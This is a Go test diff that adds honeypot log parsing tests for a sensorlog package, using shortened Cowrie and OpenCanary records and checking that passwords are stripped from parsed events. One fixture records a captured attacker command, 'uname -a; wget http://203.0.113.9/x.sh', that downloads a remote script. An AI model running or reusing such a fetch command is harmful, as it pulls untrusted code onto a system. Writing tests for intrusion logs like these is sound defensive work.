@@ -1,6 +1,8 @@
 package sensorlog
 
 import (
+	"encoding/json"
+	"strconv"
 	"strings"
 	"testing"
 
@@ -59,6 +61,37 @@ func TestParse(t *testing.T) {
 	} {
 		if e, err := Parse(line); err == nil {
 			t.Errorf("%q was read as %+v", line, e)
+		}
+	}
+}
+
+// The lines are what Cowrie 3.1 and OpenCanary 0.9 wrote, shortened.
+func TestParseHoneypots(t *testing.T) {
+	for line, want := range map[string]string{
+		`{"eventid":"cowrie.session.connect","src_ip":"192.0.2.9","dst_ip":"10.0.0.5","dst_port":2222,"protocol":"ssh","timestamp":"2026-12-26T12:57:55.590144Z"}`:                                                                       "2222 connected",
+		`{"eventid":"cowrie.login.success","src_ip":"192.0.2.9","dst_ip":"10.0.0.5","dst_port":2222,"username":"root","password":"Made-Up-123","timestamp":"2026-12-26T12:57:55.655811Z"}`:                                               "2222 tried to sign in as root",
+		`{"eventid":"cowrie.command.input","src_ip":"192.0.2.9","dst_ip":"10.0.0.5","dst_port":2222,"input":"uname -a; wget http://203.0.113.9/x.sh","timestamp":"2026-12-26T12:57:55.660487Z"}`:                                         "2222 ran uname -a; wget http://203.0.113.9/x.sh",
+		`{"dst_host":"10.0.0.5","dst_port":2121,"logdata":{"PASSWORD":"Made-Up-123","USERNAME":"admin"},"logtype":2000,"node_id":"c","src_host":"192.0.2.9","utc_time":"2026-12-26 12:57:24.237648"}`:                                    "2121 tried to sign in as admin",
+		`{"dst_host":"10.0.0.5","dst_port":6380,"logdata":{"ARGS":"Made-Up-123","CMD":"AUTH"},"logtype":17001,"node_id":"c","src_host":"192.0.2.9","utc_time":"2026-12-26 12:57:24.244851"}`:                                             "6380 sent AUTH",
+		`{"dst_host":"10.0.0.5","dst_port":8081,"logdata":{"HOSTNAME":"x","PATH":"/index.html","SKIN":"nasLogin","USERAGENT":"curl/8.5.0"},"logtype":3000,"node_id":"c","src_host":"192.0.2.9","utc_time":"2026-12-26 12:57:24.211957"}`: "8081 asked for /index.html",
+	} {
+		e, err := Parse(line)
+		if err != nil {
+			t.Errorf("%s: %v", want, err)
+			continue
+		}
+		got := strconv.Itoa(e.Flow.Port) + " " + e.Flow.Note
+		all, _ := json.Marshal(e)
+		if got != want || e.Flow.Action != event.Honeypot || e.Source.String() != "192.0.2.9" || e.Time.Year() != 2026 || strings.Contains(string(all), "Made-Up") {
+			t.Errorf("got %q in %s, want %q", got, all, want)
+		}
+	}
+	for _, line := range []string{
+		`{"eventid":"cowrie.session.closed","src_ip":"192.0.2.9","timestamp":"2026-12-26T12:57:55.670064Z"}`,
+		`{"dst_host":"","dst_port":-1,"logdata":{"msg":{"logdata":"Added service"}},"logtype":1001,"src_host":"","utc_time":"2026-12-26 12:56:33.312985"}`,
+	} {
+		if e, err := Parse(line); err == nil {
+			t.Errorf("%s was read as %+v", line, e.Flow)
 		}
 	}
 }
